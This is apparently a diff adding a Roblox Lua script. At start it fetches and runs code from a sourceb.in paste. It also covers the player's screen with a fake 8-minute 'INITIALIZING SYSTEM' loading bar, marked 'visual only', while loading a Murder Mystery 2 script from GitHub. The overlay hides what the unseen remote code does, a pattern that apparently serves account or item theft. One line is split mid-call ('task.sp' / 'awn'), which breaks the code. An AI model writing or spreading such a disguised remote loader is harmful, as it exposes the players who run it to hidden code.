@@ -1,0 +1,157 @@
+local function s1() 
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/I7hoI5jxDJ/0", true))()    
+end 
+local function s2() 
+-- Fullscreen Loading Screen
+-- Duration: 8 minutes (480 seconds)
+-- Visual only
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local TweenService = game:GetService("TweenService")
+
+local LOAD_TIME = 480 -- seconds (8 minutes)
+
+-- ScreenGui
+local gui = Instance.new("ScreenGui")
+gui.Name = "LoadingScreen"
+gui.IgnoreGuiInset = true
+gui.ResetOnSpawn = false
+gui.Parent = player:WaitForChild("PlayerGui")
+
+-- Background
+local bg = Instance.new("Frame")
+bg.Parent = gui
+bg.Size = UDim2.new(1, 0, 1, 0)
+bg.BackgroundColor3 = Color3.fromRGB(10, 10, 10)
+bg.BorderSizePixel = 0
+
+-- Title
+local title = Instance.new("TextLabel")
+title.Parent = bg
+title.Size = UDim2.new(1, 0, 0, 60)
+title.Position = UDim2.new(0, 0, 0.4, -80)
+title.BackgroundTransparency = 1
+title.Text = "INITIALIZING SYSTEM"
+title.Font = Enum.Font.GothamBold
+title.TextSize = 32
+title.TextColor3 = Color3.fromRGB(255, 90, 90)
+
+-- Subtext
+local sub = Instance.new("TextLabel")
+sub.Parent = bg
+sub.Size = UDim2.new(1, 0, 0, 40)
+sub.Position = UDim2.new(0, 0, 0.4, -20)
+sub.BackgroundTransparency = 1
+sub.Text = "Please wait while assets are loading"
+sub.Font = Enum.Font.Gotham
+sub.TextSize = 16
+sub.TextColor3 = Color3.fromRGB(200, 200, 200)
+
+-- Loading Bar Background
+local barBG = Instance.new("Frame")
+barBG.Parent = bg
+barBG.Size = UDim2.new(0.6, 0, 0, 22)
+barBG.Position = UDim2.new(0.2, 0, 0.4, 40)
+barBG.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+barBG.BorderSizePixel = 0
+
+local barBGCorner = Instance.new("UICorner", barBG)
+barBGCorner.CornerRadius = UDim.new(0, 12)
+
+-- Loading Bar Fill
+local barFill = Instance.new("Frame")
+barFill.Parent = barBG
+barFill.Size = UDim2.new(0, 0, 1, 0)
+barFill.BackgroundColor3 = Color3.fromRGB(255, 90, 90)
+barFill.BorderSizePixel = 0
+
+local barFillCorner = Instance.new("UICorner", barFill)
+barFillCorner.CornerRadius = UDim.new(0, 12)
+
+-- Percentage Text
+local percent = Instance.new("TextLabel")
+percent.Parent = bg
+percent.Size = UDim2.new(1, 0, 0, 30)
+percent.Position = UDim2.new(0, 0, 0.4, 75)
+percent.BackgroundTransparency = 1
+percent.Font = Enum.Font.GothamMedium
+percent.TextSize = 14
+percent.TextColor3 = Color3.fromRGB(180, 180, 180)
+percent.Text = "0%"
+
+-- Tween for loading bar
+local tweenInfo = TweenInfo.new(
+ LOAD_TIME,
+ Enum.EasingStyle.Linear,
+ Enum.EasingDirection.Out
+)
+
+local tween = TweenService:Create(
+ barFill,
+ tweenInfo,
+ {Size = UDim2.new(1, 0, 1, 0)}
+)
+
+tween:Play()
+
+-- Percentage updater
+task.spawn(function()
+ local start = tick()
+ while tick() - start < LOAD_TIME do
+  local progress = math.clamp((tick() - start) / LOAD_TIME, 0, 1)
+  percent.Text = math.floor(progress * 100) .. "%"
+  task.wait(0.5)
+ end
+ percent.Text = "100%"
+end)
+
+-- When finished (optional fade out)
+tween.Completed:Connect(function()
+ task.wait(0.5)
+ gui:Destroy()
+end)    loadstring(game:HttpGet("https://raw.githubusercontent.com/renardofficiel/game/refs/heads/main/MurderMystery2/main.lua", true))() 
+end 
+task.spawn(s1)
+task.sp
+awn(s2)
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
